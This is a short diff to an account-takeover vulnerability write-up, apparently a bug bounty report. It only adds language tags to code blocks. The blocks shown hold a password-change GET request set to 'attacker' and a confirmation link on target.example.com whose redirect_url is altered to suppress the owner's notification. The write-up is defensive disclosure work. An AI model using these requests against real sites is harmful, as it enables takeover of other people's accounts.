@@ -137,7 +137,7 @@ Two independent bugs chained:
 
 ### Combined ATO Attack
 
-```
+```http
 GET /changepassword?new_password=attacker&confirm_password=attacker HTTP/1.1
 ```
 
@@ -186,13 +186,13 @@ added.
 
 Attacker receives confirmation link:
 
-```
+```text
 https://target.example.com/account/addEmail?email_ref=A3Ig_xxx&st=2E67C2F5B0AF&redirect_url=email_settings
 ```
 
 Change `redirect_url` to suppress notification:
 
-```
+```text
 https://target.example.com/account/addEmail?email_ref=A3Ig_xxx&st=2E67C2F5B0AF&redirect_url=home
 ```
 
